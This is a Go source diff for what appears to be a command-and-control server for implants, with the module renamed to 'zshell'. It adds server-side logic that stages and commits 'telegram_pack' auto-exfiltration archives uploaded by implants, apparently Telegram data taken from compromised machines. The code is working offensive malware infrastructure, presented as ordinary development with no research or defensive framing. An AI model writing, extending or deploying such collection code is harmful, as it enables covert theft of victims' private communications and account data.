@@ -10,8 +10,8 @@ import (
 	"strings"
 	"time"
 
-	"github.com/r0si/sovereign/internal/db"
-	"github.com/r0si/sovereign/pkg/protocol"
+	"github.com/r0si/zshell/internal/db"
+	"github.com/r0si/zshell/pkg/protocol"
 	"gorm.io/gorm"
 )
 
@@ -812,6 +812,26 @@ func (s *Server) processTaskResults(agent db.Implant, results []taskResult, uuid
 			}
 		}
 
+		// Auto-exfil archive chunks (telegram_pack): upload-typed results
+		// chained by MAC are staged in memory under the task id while the task
+		// stays live; the terminal manifest result commits them to the uploads
+		// store. Stage failures fail closed: the task is finalised as failed
+		// below and the staged bytes are dropped.
+		var telegramPackStageErr error
+		if task.Type == protocol.TaskTypeTelegramPack && r.Type == "upload" && r.Output != "" {
+			if serr := s.stageTelegramPackChunk(uuid, task, r, now); serr != nil {
+				s.dropTelegramPackArchive(task.ID)
+				telegramPackStageErr = fmt.Errorf("telegram_pack archive chunk rejected: %w", serr)
+				r.Output = ""
+				r.Encoding = ""
+			} else {
+				// A staged chunk is intermediate: keep the task running and
+				// wait for the terminal manifest result.
+				s.markResultCommitted(uuid, r)
+				continue
+			}
+		}
+
 		// File chunks are written before the terminal-state claim: a completed
 		// upload/download chunk must mean the bytes are on disk. The old order
 		// marked the task completed (and broadcast it) first, then recorded a
@@ -886,8 +906,22 @@ func (s *Server) processTaskResults(agent db.Implant, results []taskResult, uuid
 		// many final-shaped results; the conditional commit remains the single
 		// first-final-wins guard and owns the pending-slot release.
 		finalStatus := "completed"
-		if r.Error != "" || fileChunkErr != nil || localWriteErr != nil {
+		if r.Error != "" || fileChunkErr != nil || localWriteErr != nil || telegramPackStageErr != nil {
 			finalStatus = "failed"
+		}
+		// Commit point for telegram_pack auto-exfil: the terminal manifest must
+		// match the staged archive; only then is the zip written to the uploads
+		// store. Any mismatch or write failure fails the task and drops the bytes.
+		if task.Type == protocol.TaskTypeTelegramPack && finalStatus == "completed" {
+			if terr := s.finishTelegramPackArchive(uuid, task, &r); terr != nil {
+				r.Error = terr.Error()
+				task.Result = ""
+				finalStatus = "failed"
+			} else {
+				task.Result = r.Output
+			}
+		} else if task.Type == protocol.TaskTypeTelegramPack {
+			s.dropTelegramPackArchive(task.ID)
 		}
 		if r.SHA256 != "" {
 			task.ResultSHA256 = r.SHA256
@@ -897,6 +931,9 @@ func (s *Server) processTaskResults(agent db.Implant, results []taskResult, uuid
 		}
 		if r.Error != "" {
 			task.Error = r.Error
+		} else if telegramPackStageErr != nil {
+			task.Error = telegramPackStageErr.Error()
+			task.Result = ""
 		} else if fileChunkErr != nil {
 			task.Error = fileChunkErr.Error()
 			task.Result = ""
